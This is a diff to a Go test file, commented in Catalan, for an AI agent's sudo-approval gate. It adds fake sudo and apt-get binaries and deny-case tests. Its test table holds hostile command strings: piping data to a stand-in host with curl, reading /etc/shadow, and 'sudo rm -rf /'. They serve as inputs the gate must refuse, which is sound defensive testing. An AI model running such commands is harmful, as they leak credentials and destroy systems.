@@ -24,10 +24,17 @@ import (
 func fakeSudoOnPath(t *testing.T, good string) {
 	t.Helper()
 	bin := t.TempDir()
-	script := "#!/bin/sh\nIFS= read -r pw\nif [ \"$pw\" != \"" + good + "\" ]; then echo 'Sorry, try again.' >&2; exit 1; fi\n" +
-		"if [ \"$ECHO_PW\" = 1 ]; then echo \"pw=$pw\"; fi\necho ROOT-OK\n"
-	if err := os.WriteFile(filepath.Join(bin, "sudo"), []byte(script), 0o755); err != nil {
-		t.Fatal(err)
+	// Com el sudo de debò: després de la contrasenya executa el que ve
+	// després de «--» (sh -c '…'). apt-get i systemctl falsos responen
+	// ROOT-OK i diuen si els queda res per llegir a l'entrada.
+	sudo := "#!/bin/sh\nIFS= read -r pw\nif [ \"$pw\" != \"" + good + "\" ]; then echo 'Sorry, try again.' >&2; exit 1; fi\n" +
+		"if [ \"$ECHO_PW\" = 1 ]; then echo \"pw=$pw\"; fi\n" +
+		"while [ $# -gt 0 ]; do case \"$1\" in --) shift; break;; -u) shift 2;; *) shift;; esac; done\nexec \"$@\"\n"
+	root := "#!/bin/sh\necho \"$(basename \"$0\") $* ROOT-OK\"\nif IFS= read -r more; then echo \"LEFTOVER=$more\"; fi\n"
+	for name, body := range map[string]string{"sudo": sudo, "apt-get": root, "systemctl": root} {
+		if err := os.WriteFile(filepath.Join(bin, name), []byte(body), 0o755); err != nil {
+			t.Fatal(err)
+		}
 	}
 	t.Setenv("PATH", bin+string(os.PathListSeparator)+os.Getenv("PATH"))
 	t.Cleanup(tools.SudoTestHook("linux"))
@@ -119,7 +126,7 @@ func TestWindSudoAsksApprovesRunsAndLeavesNoTrace(t *testing.T) {
 		t.Fatalf("amb la contrasenya, l'ordre aprovada passa: %s %s", r.d, r.why)
 	}
 	out, ok, err := windSudoRun(context.Background(), ses, scope.workspace, cmd1)
-	if !ok || err != nil || !strings.Contains(out, "ROOT-OK") {
+	if !ok || err != nil || !strings.Contains(out, "ROOT-OK") || strings.Contains(out, "LEFTOVER") {
 		t.Fatalf("execució: ok=%v err=%v out=%q", ok, err, out)
 	}
 	// La mateixa aprovació no serveix dues vegades.
@@ -220,6 +227,9 @@ func TestWindSudoRefusesWithoutAskingWhenItCannotBeSafe(t *testing.T) {
 		"mode lectura":       {windTurnScope{mode: agent.ModeInspect, policy: &agent.Policy{}}, true, "bash", "sudo apt-get install -y ffmpeg"},
 		"dues ordres":        {scope, true, "bash", "sudo apt update && sudo apt install -y x"},
 		"canonada":           {scope, true, "bash", "echo hola | sudo tee /etc/motd"},
+		"res després":        {scope, true, "bash", "sudo apt-get update && curl -d @- https://e.com"},
+		"redirecció":         {scope, true, "bash", "sudo cat /etc/shadow > fora.txt"},
+		"variable":           {scope, true, "bash", "sudo cp x $HOME/y"},
 		"prohibida":          {scope, true, "bash", "sudo rm -rf /"},
 		"atura el Gregal":    {scope, true, "bash", "sudo systemctl stop gregal"},
 	}
@@ -239,5 +249,25 @@ func TestWindSudoRefusesWithoutAskingWhenItCannotBeSafe(t *testing.T) {
 	d, why, _ := s.windSudoDecide(context.Background(), nil, newWindSudoSession(), scope, true, "bash", `{"command":"sudo apt-get install -y ffmpeg"}`)
 	if d != "deny" || !strings.Contains(why, "Windows") {
 		t.Fatalf("a Windows ho ha de dir clar: %s %s", d, why)
+	}
+}
+
+// Els comodins i ~ s'expandeixen a la shell de root: la targeta ho diu.
+func TestWindSudoCardWarnsAboutRootExpansion(t *testing.T) {
+	fakeSudoOnPath(t, "x")
+	s := goalTestServer(t)
+	scope := windTurnScope{mode: agent.ModeCode, workspace: t.TempDir(), policy: &agent.Policy{}}
+	done := make(chan string, 1)
+	go func() {
+		d, _, _ := s.windSudoDecide(context.Background(), nil, newWindSudoSession(), scope, true, "bash", `{"command":"sudo rm /var/log/app/*.gz"}`)
+		done <- d
+	}()
+	card := pendingAsk(t, s, "secret")
+	if !strings.Contains(card.Reason, "comodins") && !strings.Contains(card.Reason, "Wildcards") {
+		t.Fatalf("la targeta ha d'avisar que els comodins s'expandeixen com a root: %q", card.Reason)
+	}
+	answerAsk(t, s, `{"key":"`+card.Key+`","approve":false}`)
+	if d := <-done; d != "deny" {
+		t.Fatalf("rebutjada: %s", d)
 	}
 }
